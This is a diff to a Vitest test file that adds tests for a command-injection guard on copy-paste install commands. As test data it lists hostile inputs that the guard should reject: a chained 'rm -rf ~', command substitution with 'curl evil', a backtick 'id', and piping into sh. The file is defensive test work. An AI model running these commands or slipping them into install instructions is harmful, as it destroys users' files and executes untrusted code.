@@ -1,6 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { listPublishedTools } from "@/lib/catalog";
-import { safeExternalHref } from "@/lib/resource-links";
+import { safeExternalHref, safeInstallCommand } from "@/lib/resource-links";
 import { serializeJsonLd } from "@/lib/seo";
 
 describe("safeExternalHref (stored-XSS guard for third-party URLs)", () => {
@@ -49,5 +49,28 @@ describe("listPublishedTools input validation", () => {
       expect(r.tools).toEqual([]);
       expect(r.dbConnected).toBe(true);
     }
+  });
+});
+
+describe("safeInstallCommand (copy-paste command injection guard)", () => {
+  it.each([
+    "claude mcp add x -- npx -y pkg; rm -rf ~",
+    "npx $(curl evil)",
+    "npx `id`",
+    "claude mcp add --transport http x https://x.test/mcp?a=1&b=2",
+    "npx pkg | sh",
+    "npx pkg & curl evil",
+    "npx pkg &&curl evil",
+  ])("hides %s", (cmd) => {
+    expect(safeInstallCommand(cmd)).toBeNull();
+  });
+
+  it.each([
+    "claude mcp add --transport http x 'https://x.test/mcp?a=1&b=2'",
+    "/plugin marketplace add acme/tools\n/plugin install linter@acme-tools",
+    "npx skills add vercel-labs/skills --skill find-skills",
+    "git clone https://github.com/anthropics/skills.git && cp -r skills/skills/mcp-builder ~/.claude/skills/",
+  ])("keeps %s", (cmd) => {
+    expect(safeInstallCommand(cmd)).toBe(cmd);
   });
 });
